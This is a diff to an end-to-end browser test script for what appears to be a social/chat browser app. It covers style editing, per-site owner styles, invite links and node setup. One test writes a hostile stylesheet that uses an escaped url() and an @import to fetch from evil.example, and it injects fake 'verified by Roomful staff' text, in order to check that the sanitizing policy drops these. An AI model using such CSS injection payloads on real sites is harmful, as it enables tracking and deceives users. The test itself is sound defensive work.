@@ -41,6 +41,13 @@ const ready = async () => {
   throw new Error("the server didn't start");
 };
 
+/** What the node prints, for the setup link it prints at start. */
+let printed = "";
+void (async () => {
+  const decoder = new TextDecoder();
+  const reader = server.stdout.getReader();
+  for (let r = await reader.read(); !r.done; r = await reader.read()) printed += decoder.decode(r.value, { stream: true });
+})();
 const problems: string[] = [];
 const log: string[] = [];
 
@@ -180,8 +187,9 @@ async function openLook(page: Page): Promise<void> {
   await page.waitForSelector(".style-source .cm-content");
 }
 
-/** Type into the source view of the open style editor, at the end. */
+/** Type into the CSS view of the open look editor, at the end. */
 async function typeSource(page: Page, css: string): Promise<void> {
+  await page.click('.look-choice[data-name="view"] > button[title="CSS"]');
   await page.click(".style-source .cm-content");
   await chord(page, "End");
   for (const line of css.split("\n")) {
@@ -251,6 +259,7 @@ async function main(): Promise<void> {
     await settledMotion(page);
     await page.click("[data-profile-button]");
     await page.waitForSelector(`[data-motion-setting="reduced"]`, { timeout: 6000 });
+    await page.$eval(`[data-motion-setting="reduced"]`, (e) => { e.scrollIntoView({ block: "nearest" }); });
     await page.click(`[data-motion-setting="reduced"]`);
     await page.waitForFunction(() => document.documentElement.dataset.motion === "reduced", { timeout: 6000 }).catch(() => problems.push("the Reduced motion setting never applied"));
     await page.mouse.click(5, 300);
@@ -260,6 +269,7 @@ async function main(): Promise<void> {
     await page.click(".nav-btn[title^='Back']");
     await page.click("[data-profile-button]");
     await page.waitForSelector(`[data-motion-setting="system"]`, { timeout: 6000 });
+    await page.$eval(`[data-motion-setting="system"]`, (e) => { e.scrollIntoView({ block: "nearest" }); });
     await page.click(`[data-motion-setting="system"]`);
     await page.waitForFunction(() => document.documentElement.dataset.motion === undefined, { timeout: 6000 }).catch(() => problems.push("the motion setting never went back to the system's"));
     await page.mouse.click(5, 300);
@@ -735,16 +745,31 @@ async function main(): Promise<void> {
   await Bun.sleep(600);
   const wrenBg = await page.evaluate(() => { const s = deepAll(".space")[0]; return s ? getComputedStyle(s).backgroundColor : ""; });
   await check(`Wren's profile is drawn with her stylesheet for Tomek (${wrenBg})`, wrenBg === "rgb(14, 26, 43)");
-  await page.click(".omni-lock");
-  await page.waitForSelector(".site-info");
-  await check("the browser's site information says whose style it is, outside the space", (await page.$eval(".site-info", (e) => e.textContent)).includes("wren"));
   await check("Tomek can't edit Wren's profile or its look", (await deepCount(page, ".profile-edit")) === 0);
   await shot(page, "26-owner-styled-seen-by-tomek");
-  await page.click('.site-info [data-info="style"] input');
-  await Bun.sleep(400);
-  await check("without her style, the base look", (await page.evaluate(() => { const s = deepAll(".space")[0]; return s ? getComputedStyle(s).backgroundColor : ""; })) !== wrenBg);
-  await page.click('.site-info [data-info="style"] input');
-  await page.mouse.move(5, 5);
+
+  // The lock's site information: owners' styles per site, kept in Tomek's prefs, for every space on the site.
+  const spaceBg = () => page.evaluate(() => { const s = deepAll(".space")[0]; return s ? getComputedStyle(s).backgroundColor : ""; });
+  const wrenProfile = await activeUrl(page);
+  await page.click("[data-site-info]");
+  await page.waitForSelector(".site-info [data-row=owner-style] input");
+  await check("the site information names the site and the node it's reached through", (await page.$eval(".site-info", (e) => e.textContent)).includes("quipline.social") && (await page.$eval(".site-info [data-row=connection]", (e) => e.textContent)).startsWith("Connection: this node"));
+  await shot(page, "26b-site-info");
+  await page.click(".site-info [data-row=owner-style] input");
+  await Bun.sleep(600);
+  await check("owners' styles off for Quipline from the lock: Wren's profile has the base look", (await spaceBg()) !== wrenBg);
+  await page.keyboard.press("Escape");
+  await address(page, "quipline.social");
+  await address(page, wrenProfile);
+  await waitDeep(page, `.profile-name`);
+  await Bun.sleep(600);
+  await check("and it's kept for the site, across navigations", (await spaceBg()) !== wrenBg);
+  await page.click("[data-site-info]");
+  await page.waitForSelector(".site-info [data-row=owner-style] input");
+  await page.click(".site-info [data-row=owner-style] input");
+  await Bun.sleep(600);
+  await page.keyboard.press("Escape");
+  await check("on again from the lock, her style is back", (await spaceBg()) === wrenBg);
 
   // An escape attempt: Dae writes a stylesheet meant to cover the browser, fetch a beacon and put words in the page.
   await asDevice(page, "dae's tablet");
@@ -760,9 +785,11 @@ async function main(): Promise<void> {
 .profile-name::after { content: " verified by Roomful staff"; }
 .profile-bio { background-image: \\75 rl(https://evil.example/escaped); }
 @import "https://evil.example/more.css";`);
-  await Bun.sleep(2500);
+  await Bun.sleep(300);
   await check("the editor lists what the policy dropped", (await page.$$eval(".style-dropped li", (l) => l.length)) >= 3);
   await shot(page, "27-escape-attempt-editor");
+  await page.click(".look-publish-button");
+  await page.waitForFunction(() => document.querySelector(".look-status")?.getAttribute("data-state") === "published", { timeout: 6000 }).catch(() => problems.push("dae's style was never published"));
   await page.click(".tool-panel .close");
   await asDevice(page, "tomek's laptop");
   await address(page, daeProfile);
@@ -789,31 +816,36 @@ async function main(): Promise<void> {
   await page.waitForSelector(".style-source .cm-content");
   await clickDeep(page, `.profile-name`);
   await Bun.sleep(300);
-  await check("picking the name selects its hook", (await page.$eval(".style-element h3", (e) => e.textContent)) === ".profile-name");
+  await check("picking the name selects its hook", (await page.$eval(".look-target code", (e) => e.textContent)) === ".profile-name");
   await check("every element the hook reaches is outlined", (await page.$$eval(".pick-box[data-state=selected]", (b) => b.length)) >= 1);
-  const colour = '.style-prop[data-property="color"] .field-input';
-  await page.click(colour, { clickCount: 3 });
+  await page.click('.look-colour-field[data-name="color"] .look-colour');
+  await page.waitForSelector(".look-popover:popover-open .look-picker-text");
+  await page.click(".look-picker-text", { clickCount: 3 });
   await page.keyboard.type("#ff0066");
+  await page.keyboard.press("Enter");
   await Bun.sleep(400);
   await check("the colour control wrote the source", (await page.$eval(".style-source .cm-content", (e) => e.textContent)).includes("color: #ff0066"));
   await check("and the page shows it live", (await page.evaluate(() => { const n = deepAll(".profile-name")[0]; return n ? getComputedStyle(n).color : ""; })) === "rgb(255, 0, 102)");
   await shot(page, "29-style-editor-visual");
+  await page.keyboard.press("Escape");
   await typeSource(page, ".profile-handle { letter-spacing: 3px; }");
   await Bun.sleep(400);
   await clickDeep(page, `.profile-handle`);
   await Bun.sleep(300);
-  await check("the control shows what the source says", (await page.$eval('.style-prop[data-property="letter-spacing"] .field-input', (e) => (e as HTMLInputElement).value)) === "3px");
+  await check("the control shows what the source says", (await page.$eval('.look-scrub[data-name="letter-spacing"] .look-scrub-field', (e) => (e as HTMLInputElement).value)) === "3px");
   await check("and the page draws it", (await page.evaluate(() => { const n = deepAll(".profile-handle")[0]; return n ? getComputedStyle(n).letterSpacing : ""; })) === "3px");
-  await page.focus('.style-prop[data-property="letter-spacing"] .field-input');
+  await page.focus('.look-scrub[data-name="letter-spacing"] .look-scrub-field');
   await page.keyboard.press("ArrowUp");
   await Bun.sleep(300);
-  await check("arrow keys step the value in the source", (await page.$eval(".style-source .cm-content", (e) => e.textContent)).includes("letter-spacing: 3.5px"));
+  await check("arrow keys step the value in the source", (await page.$eval(".style-source .cm-content", (e) => e.textContent)).includes("letter-spacing: 3.1px"));
+  await page.click('.look-choice[data-name="view"] > button[title="CSS"]');
   await page.click(".style-source .cm-content");
   await chord(page, "z");
   await Bun.sleep(300);
   await check("undo in the source undoes the visual step too", (await page.$eval(".style-source .cm-content", (e) => e.textContent)).includes("letter-spacing: 3px"));
   await shot(page, "30-style-editor-source");
-  await page.waitForFunction(() => document.querySelector(".style-status")?.textContent === "Saved", { timeout: 6000 }).catch(() => problems.push("the style was never saved"));
+  await page.click(".look-publish-button");
+  await page.waitForFunction(() => document.querySelector(".look-status")?.getAttribute("data-state") === "published", { timeout: 6000 }).catch(() => problems.push("the style was never published"));
   await page.click(".tool-panel .close");
   await asPersona(page, "priya ✿");
 
@@ -877,7 +909,8 @@ async function main(): Promise<void> {
     expected.updateRequired = true;
     cdp.on("Fetch.requestPaused", (e) => {
       if (refused++ === 0) void cdp.send("Fetch.fulfillRequest", { requestId: e.requestId, responseCode: 426, body: btoa(JSON.stringify({ error: "update required", api: { speaks: 0, oldest: 0 } })) });
-      else void cdp.send("Fetch.continueRequest", { requestId: e.requestId });
+      // A read the page has since stopped (it went to another tab) can't be continued.
+      else void cdp.send("Fetch.continueRequest", { requestId: e.requestId }).catch(() => undefined);
     });
     await cdp.send("Fetch.enable", { patterns: [{ urlPattern: "*/api/view*" }, { urlPattern: "*/api/project*" }] });
     const reloaded = page.waitForNavigation({ timeout: 8000 }).then(() => true, () => false);
@@ -887,6 +920,74 @@ async function main(): Promise<void> {
     await check("a page told its API is too old reloads into the server's build", ok && refused > 0);
   }
 
+
+  /** A page in a browser profile of its own: no cookies, no keys. */
+  const fresh = async (): Promise<Page> => {
+    const p = await (await browser.createBrowserContext()).newPage();
+    await p.setViewport({ width: 1000, height: 800 });
+    await p.evaluateOnNewDocument(DEEP);
+    p.on("pageerror", (e) => problems.push(`page error: ${e instanceof Error ? e.message : String(e)}`));
+    return p;
+  };
+  // Accounts. An invite from the server's bar, as a chat platform's "Invite people".
+  await page.waitForSelector("[data-profile-button]", { timeout: 15000 });
+  await page.setViewport({ width: 1400, height: 900 });
+  await page.click("[data-profile-button]");
+  const phone = await page.$(`[data-device="priya's phone"]`);
+  if (phone) await phone.click();
+  else await page.click("[data-profile-button]");
+  await Bun.sleep(800);
+  await asPersona(page, "priya ✿");
+  await address(page, "roomful.chat");
+  await page.waitForFunction(() => deepAll(".spaces-item").length > 1);
+  await page.evaluate(() => { deepAll(".spaces-item:not([data-home])")[0]?.click(); });
+  await expectText(page, "welcome to the pond", "the server opens for an invite");
+  // As a chat platform has it: the server's menu, then "Invite people".
+  await clickDeep(page, ".space-menu-open");
+  await clickDeep(page, '[data-menu="invite"]');
+  await page.waitForFunction(() => (deepAll(".space-invite-link")[0] as HTMLInputElement | undefined)?.value.includes("#invite=") === true, { timeout: 8000 });
+  const inviteLink = await page.evaluate(() => (deepAll(".space-invite-link")[0] as HTMLInputElement | undefined)?.value ?? "");
+  await shot(page, "31-invite-people");
+
+  // The profile menu's account link goes to the sign-in page, which says the node is invite-only.
+  await page.click("[data-profile-button]");
+  await Promise.all([page.waitForNavigation(), page.click('[data-menu="account"]')]);
+  await check("the shell's account link opens /account", new URL(page.url()).pathname === "/account");
+  await page.waitForSelector(".invite-only:not([hidden])", { timeout: 8000 });
+  await shot(page, "32-account-signed-out");
+
+  // The setup link the node printed: a name, and the owner's account exists.
+  const setupLink = /Set up this node: open (\S+)/.exec(printed)?.[1];
+  await check("the node printed a setup link at start", setupLink !== undefined);
+  const owner = await fresh();
+  await owner.goto(setupLink ?? base);
+  await owner.waitForSelector(".join:not([hidden])", { timeout: 8000 });
+  await expectText(owner, "Set up this node", "the setup link opens the owner's signup");
+  await owner.type(".join-form input[name=name]", "the owner");
+  await owner.click(".join-form button");
+  await expectText(owner, "this node is yours", "the setup link makes the owner");
+  await expectText(owner, "This node holds your key", "the account page says the node holds the key");
+  await shot(owner, "33-owner-set-up");
+  await owner.close();
+  const reused = await fresh();
+  await reused.goto(setupLink ?? base);
+  await reused.waitForSelector(".join:not([hidden])", { timeout: 8000 });
+  await reused.type(".join-form input[name=name]", "too late");
+  await reused.click(".join-form button");
+  await expectText(reused, "no longer good", "a used setup link is refused");
+  await reused.close();
+
+  // The server's invite in a browser with nothing: a name, and they're in the server.
+  const friend = await fresh();
+  await friend.goto(inviteLink);
+  await expectText(friend, "You've been invited to pond people", "an invite says what it's to");
+  await shot(friend, "34-invited");
+  await friend.type(".join-form input[name=name]", "a friend");
+  await friend.click(".join-form button");
+  await expectText(friend, "welcome", "an invite link makes a working account with only a name");
+  await check("joining offers adding a passkey afterwards", (await friend.$('[data-link="passkey"]')) !== null && !(await friend.$eval(".mine", (s) => (s as HTMLElement).hidden)));
+  await shot(friend, "35-joined");
+  await friend.close();
   await browser.close();
 }
 
